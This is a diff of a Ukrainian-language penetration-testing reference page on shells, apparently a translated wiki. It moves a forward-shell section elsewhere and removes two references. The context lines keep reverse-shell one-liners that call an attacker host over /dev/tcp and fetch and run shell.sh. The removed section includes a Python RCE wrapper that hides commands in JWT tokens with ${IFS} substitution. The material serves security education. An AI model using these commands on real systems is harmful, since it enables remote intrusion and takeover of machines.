@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Оболонка прямого з’єднання
-
-Якщо доступне RCE, але зворотну оболонку блокує брандмауер, NAT або фільтрація вихідного трафіку, оболонка прямого з’єднання через канал RCE може забезпечити напівінтерактивний сеанс.<sup>[[12]](#references)</sup>
-
-Для цього рекомендується інструмент [toboggan](https://github.com/n3rada/toboggan.git), який обгортає механізм виконання команд в інтерактивний сеанс.<sup>[[12]](#references)</sup>
-
-Щоб скористатися toboggan, створіть модуль Python, налаштований під контекст RCE цільової системи; інтерфейс модуля очікує функцію `execute(command, timeout)`, яка повертає вивід команди.<sup>[[12]](#references)</sup> Наприклад, модуль `nix.py` можна побудувати так:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Запустіть модуль за допомогою поточного формату командного рядка toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Це запускає інтерактивний сеанс. Для вбудованого бекенда Burp Suite використовуйте `toboggan --request burp_request.xml`; для бекенда-обгортки команд використовуйте `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Інший варіант — реалізація оболонки прямого з’єднання від `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Потрібно змінити такі частини:<sup>[[13]](#references)</sup>
-
-- URL вразливого хоста
-- Префікс і суфікс вашого корисного навантаження (якщо є)
-- Спосіб надсилання корисного навантаження (заголовки? дані? додаткова інформація?)
-
-Після цього можна **надсилати команди** або скористатися **командою `upgrade`** , щоб отримати повноцінний PTY; реалізація опитує вивід приблизно кожні 1,3 секунди.<sup>[[13]](#references)</sup>
+Якщо наявний канал RCE працює, але брандмауер, NAT або фільтрація вихідного трафіку блокують зворотне shell-з’єднання, натомість використовуйте [прямі оболонки через канал RCE](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Довідник Bash: перенаправлення](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Довідник Bash: запуск Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Інструкції з розгортання Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
